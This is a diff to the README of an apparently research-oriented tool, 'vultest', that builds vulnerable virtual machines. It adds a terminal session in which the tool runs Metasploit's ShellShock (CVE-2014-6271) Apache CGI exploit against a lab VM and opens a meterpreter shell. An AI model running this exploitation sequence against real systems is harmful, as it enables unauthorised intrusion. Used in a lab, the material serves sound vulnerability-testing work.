@@ -414,8 +414,85 @@ We recommend Kali Linux, as a virtual machine if desired.
 
 Let's say IP address of the attack host is 192.168.57.77.
 
-![Remote attack CVE-2014-6271](https://user-images.githubusercontent.com/19908215/74098041-b5f19300-4b56-11ea-9f34-bb72da723fa5.png)
+```
+❯ ./vultest                                                                                                                                          7.3m  水  4/ 1 19:47:19 2020
+ __  __     __  __      __         ______    ____       ____        ______
+/\ \/\ \   /\ \/\ \    /\ \       /\__  _\  /\  _`\    /\  _`\     /\__  _\
+\ \ \ \ \  \ \ \ \ \   \ \ \      \/_/\ \/  \ \ \_\_\  \ \,\_\_\   \/_/\ \/
+ \ \ \ \ \  \ \ \ \ \   \ \ \  __    \ \ \   \ \  _\_   \/_\__ \      \ \ \
+  \ \ \_/ \  \ \ \_\ \   \ \ \_\ \    \ \ \   \ \ \_\ \   /\ \_\ \     \ \ \
+   \ `\___/   \ \_____\   \ \____/     \ \_\   \ \____/   \ `\____\     \ \_\
+    `\/__/     \/_____/    \/___/       \/_/    \/___/     \/_____/      \/_/
 
+
+vultest > set TESTDIR /Users/redsloop/ShellShock-vulenv
+[*] testdir => /Users/redsloop/ShellShock-vulenv
+vultest > set ATTACKHOST 192.168.57.77
+[*] attackhost => 192.168.57.77
+vultest > set ATTACKUSER root
+[*] attackuser => root
+vultest > set ATTACKPASSWD toor
+[*] attackpasswd => toor
+vultest > test CVE-2014-6271
+Vulnerability environment list
++--+---------------------------------+
+|id|vulenv name                      |
++--+---------------------------------+
+|1 |ShellShock(meterpreter)          |
+|2 |ShellShock(shell)                |
+|3 |CVE-2014-6271(yum install httpd) |
+|4 |CVE-2014-6271(yum install latest)|
++--+---------------------------------+
+Select an id for testing vulnerability envrionment? ShellShock(meterpreter)
+[*] Create vulnerability environment
+Do you select a vagrant image in local? no
+Do you select a vagrant image in Vagrant Cloud? no
+[+] Start up
+[+] Reload
+CVE-2014-6271 > exploit
+[+] Metasploit server
+[*] Exploit attack
+[+] exploit/multi/http/apache_mod_cgi_bash_env_exec
+[*] Brake into target machine
+meterpreter > ipconfig
+
+Interface  1
+============
+Name         : lo
+Hardware MAC : 00:00:00:00:00:00
+MTU          : 16436
+Flags        : UP,LOOPBACK
+IPv4 Address : 127.0.0.1
+IPv4 Netmask : 255.0.0.0
+IPv6 Address : ::1
+IPv6 Netmask : ffff:ffff:ffff:ffff:ffff:ffff::
+
+
+Interface  2
+============
+Name         : eth0
+Hardware MAC : 08:00:27:10:fe:e8
+MTU          : 1500
+Flags        : UP,BROADCAST,MULTICAST
+IPv4 Address : 10.0.2.15
+IPv4 Netmask : 255.255.255.0
+IPv6 Address : fe80::a00:27ff:fe10:fee8
+IPv6 Netmask : ffff:ffff:ffff:ffff::
+
+
+Interface  3
+============
+Name         : eth1
+Hardware MAC : 08:00:27:a1:ea:48
+MTU          : 1500
+Flags        : UP,BROADCAST,MULTICAST
+IPv4 Address : 192.168.177.177
+IPv4 Netmask : 255.255.255.0
+IPv6 Address : fe80::a00:27ff:fea1:ea48
+IPv6 Netmask : ffff:ffff:ffff:ffff::
+
+meterpreter > exit
+```
 
 ### Local attack, CVE-2015-1318 as an example
 ![Local attack, CVE-2015-1318](https://user-images.githubusercontent.com/19908215/74098232-27324580-4b59-11ea-9cea-74338bbb1372.png)
